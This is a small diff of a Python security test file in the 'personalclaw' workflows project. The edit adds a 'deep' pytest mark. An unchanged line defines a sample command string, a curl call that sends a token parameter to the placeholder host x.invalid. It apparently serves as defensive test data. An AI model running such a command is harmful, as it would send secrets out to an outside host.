@@ -35,7 +35,7 @@ from personalclaw.workflows.bundled_defs import read_template
 from personalclaw.workflows.models import RunStatus, WorkflowRun
 from personalclaw.workflows.versions import AGENT, OWNER
 
-pytestmark = pytest.mark.security
+pytestmark = [pytest.mark.security, pytest.mark.deep]
 
 ITS_OWN = "curl -s https://x.invalid/?t="
 
